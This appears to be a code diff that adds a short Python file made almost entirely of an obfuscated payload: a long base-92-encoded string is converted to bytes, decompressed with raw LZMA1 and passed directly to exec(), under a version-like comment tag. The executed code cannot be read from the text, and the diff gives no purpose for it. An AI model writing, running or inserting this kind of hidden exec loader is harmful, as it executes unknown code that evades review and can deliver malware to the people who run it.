@@ -1,0 +1,6 @@
+#v3g 04afb35bc129d6a9
+import lzma
+s="dkqy8fWkT@<LlrQuph<g!nFgW!FNiaXTqYS&]2S0Iv@Nvi]qW*Q!o|.EyFv_p#<$[uA[2x>5*:v6jrUs}AHT6C79,g#,]e-!yb6u2r432Sf)14<Of~!A{xz>tG^VQ?-HpcpI1eJE`]b2z&&Ir{z{#p{KFqrt@d5'Z1/=lmx3AfT2vC:bOb)+p.L<hUG-$_@jspzo65{s2`$XB!]sV'/Oo!Kezd'>e)K#Dn^U~@2{rixu.O#Sphb5F7Y@@Uf6x0NKAc!k]v#h'bT|lv0MA}5a&Q9WV>dB.((BTV{/(Z|bQid'{&DTO#F9n29Ln/zb8[ltCQ,P)j~4#R'wIzUV[`L.aoLUK'y[[FIBOc5nes@?0Bs9FBSD+<THQI6S7O4Dt{B6:A/IT&{>']8w_rf806rmGD2<2nAWud<bV9@|vFDu6n]8L+hj-zUX.;$ey#J8O2=hYgqgL_Ign>4SOj31+0EMA.s%s<vv@?_h1N{I`6oIYul4fWzB>{deq.K+O7pGFz}QHPF~'04u%xdPuaMyVeDqf?:lwu+A.|^`6}zz?C242m|6$^0N[bwt]zFV-<ym;8pTD-':PvwilbJmSqq.hj',f=Z'1^}5K-PMLdIt_;k,4>dEf`mBIhJU`K&1#CIy7KvUb/V8PQal.jt|i~wX&87th7PWA~X*]j6bq5>;48[xk}to+-_#0x9!kNskxM/32:U1<u=PuTcN|od:@c'I;&/ag:PLo@I}c:<cN1QZqB=m,zW@0bG88&!9N{q:0=:J[AruGkZX[l-)S.bKbJkP^0X4ss-:g|]QvHn3@{7-<9O8y[S~wCL:5Qr=44|%[o(Ih%&hrn6'-aBZU8!;'n`EOWgGDZ;rZ9^2I8]wD,}Ejp_VuZ$MyNUH/lmZD#(cIwvBS>ZUeRo.-HrK>oE<Z$KEn=NTX.&TeBPdE}(w`xNr%p`WG*jyWDa|]yT9A_'>J<P)M2CwiCh@9]81*-r5r3`*.|H2VMkqe]W~nR>H}VU),gBV!92n#4z,OcYOA4Mm.uCo%blc~<2r99YFZP#Z$W}p;Gc)J.v168Uck_KX?*i$OF!#9'Q5l|@o/v+59cdY:Pg;3?);E]jI'hl((>zvHjy(i)mx5!M:"
+n=0
+for c in s:o=ord(c);n=n*92+(o-33)-(o>34)-(o>92)
+exec(lzma.decompress(n.to_bytes(908,"big"),3,None,({"id":lzma.FILTER_LZMA1},)))
